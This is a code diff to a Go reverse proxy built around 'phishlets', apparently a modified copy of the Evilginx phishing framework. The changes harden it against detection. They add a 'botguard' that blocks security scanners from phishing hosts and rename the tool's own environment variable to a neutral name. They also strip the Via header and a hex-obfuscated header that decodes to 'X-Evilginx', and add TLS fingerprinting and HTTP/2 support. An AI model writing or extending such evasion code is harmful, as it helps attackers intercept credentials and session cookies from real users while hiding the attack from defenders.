@@ -78,6 +78,7 @@ type HttpProxy struct {
 	auto_filter_mimes []string
 	ip_mtx            sync.Mutex
 	session_mtx       sync.Mutex
+	botguard          *Botguard
 }
 
 type ProxySession struct {
@@ -129,6 +130,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 		ip_whitelist:      make(map[string]int64),
 		ip_sids:           make(map[string]string),
 		auto_filter_mimes: []string{"text/html", "application/json", "application/javascript", "text/javascript", "application/x-javascript"},
+		botguard:          NewBotguard(cfg),
 	}
 
 	p.Server = &http.Server{
@@ -146,6 +148,10 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 		} else {
 			log.Info("enabled proxy: " + cfg.proxyConfig.Address + ":" + strconv.Itoa(cfg.proxyConfig.Port))
 		}
+	}
+
+	if err := p.setupFingerprint(); err != nil {
+		log.Error("fingerprint: %v", err)
 	}
 
 	p.cookieName = strings.ToLower(GenRandomString(8))
@@ -218,6 +224,23 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 
 			pl := p.getPhishletByPhishHost(req.Host)
 			remote_addr := from_ip
+
+			// Botguard — passive bot detection
+			if pl != nil {
+				whitelisted := p.isWhitelistedIP(remote_addr, pl.Name)
+				if !whitelisted {
+					session_cookie := getSessionCookieName(pl.Name, p.cookieName)
+					if sc, err := req.Cookie(session_cookie); err == nil {
+						if _, ok := p.sids[sc.Value]; ok {
+							whitelisted = true
+						}
+					}
+				}
+				if isBot, reason := p.botguard.Check(remote_addr, req, whitelisted); isBot {
+					p.botguard.logBlock(reason, remote_addr, req.Host)
+					return p.blockRequest(req)
+				}
+			}
 
 			redir_re := regexp.MustCompile("^\\/s\\/([^\\/]*)")
 			js_inject_re := regexp.MustCompile("^\\/s\\/([^\\/]*)\\/([^\\/]*)")
@@ -598,7 +621,9 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 					}
 				}
 
-				req.Header.Set("Cache-Control", "no-cache")
+				if req.Header.Get("Cache-Control") == "" && strings.Contains(req.URL.Path, "/login") {
+		req.Header.Set("Cache-Control", "no-cache")
+	}
 
 				sec_fetch_dest := req.Header.Get("Sec-Fetch-Dest")
 				if sec_fetch_dest != "" {
@@ -841,10 +866,10 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 				}
 			}
 
-			// --- per-phishlet custom UA, then global EVILGINX_UA fallback ---
+			// --- per-phishlet custom UA, then global PROXY_UA_OVERRIDE fallback ---
 			if pl != nil && pl.customUa != "" {
 				req.Header.Set("User-Agent", pl.customUa)
-			} else if ua := os.Getenv("EVILGINX_UA"); ua != "" {
+			} else if ua := os.Getenv("PROXY_UA_OVERRIDE"); ua != "" {
 				req.Header.Set("User-Agent", ua)
 			}
 			for k := range req.Header {
@@ -857,6 +882,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 			req.Header.Del("X-Forwarded-Host")
 			req.Header.Del("X-Forwarded-Proto")
 			req.Header.Del("X-Real-IP")
+	req.Header.Del("Via")
 			req.Header.Del(string([]byte{0x58, 0x2d, 0x45, 0x76, 0x69, 0x6c, 0x67, 0x69, 0x6e, 0x78}))
 			return req, nil
 		})
@@ -1474,7 +1500,11 @@ func (p *HttpProxy) TLSConfigFromCA() func(host string, ctx *goproxy.ProxyCtx) (
 		if !p.developer {
 
 			tls_cfg.GetCertificate = p.crt_db.magic.GetCertificate
-			tls_cfg.NextProtos = []string{"http/1.1", tlsalpn01.ACMETLS1Protocol}
+			nextProtos := []string{"http/1.1", tlsalpn01.ACMETLS1Protocol}
+			if p.cfg.GetHttp2() {
+				nextProtos = append([]string{"h2"}, nextProtos...)
+			}
+			tls_cfg.NextProtos = nextProtos
 
 			return tls_cfg, nil
 		} else {
